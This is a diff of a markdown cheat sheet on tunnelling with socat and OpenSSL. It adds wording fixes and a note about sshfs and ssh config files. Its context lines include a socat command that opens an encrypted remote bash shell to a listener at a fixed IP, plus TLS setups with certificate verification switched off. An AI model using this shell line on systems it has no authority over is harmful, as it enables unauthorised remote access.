@@ -603,7 +603,7 @@ openssl req -newkey rsa:2048 -nodes -keyout cert.key -x509 -days 1000 -out cert.
 cat cert.key cert.crt > sslkey.pem
 ```
 
-Add OpenSsl listener:
+Add OpenSSL listener:
 ```bash
 socat -d -d OPENSSL-LISTEN:2223, cert=sslkey.pem, verify=0
 ```
@@ -615,6 +615,8 @@ socat -d -d OPENSSL-CONNECT:191.1.1.123:2223, verify=0 EXEC:/bin/bash
 ```
 
 ### ssh via HTTPS/OPENSSH
+Let the connector connect to the listener via ssh:
+
 ```bash
 # Create cert
 openssl req -newkey rsa:2048 -nodes -keyout sshsocatcert.key -x509 -days 1000 -out sshsocatcert.crt
@@ -627,7 +629,7 @@ sudo socat -ddd OPENSSL-LISTEN:443,fork,cipher=aNULL,verify=0,cert=sshsocatcert.
 ssh -o ProxyCommand='socat -dd STDIO OPENSSL-CONNECT:%h:443,compress=auto,cipher=HIGH,verify=0' 192.1.1.123
 ```
 
-Alternatively put the proxy config in the `~/.ssh.config` file:
+Alternatively (you must do it if you use `sshfs` because it does not support the `-o` option) put the proxy config in the `~/.ssh.config` file:
 ```s
 Host 192.1.1.123
         ProxyCommand    socat STDIO OPENSSL-CONNECT:%h:443,cipher=aNULL,verify=0,compress=auto
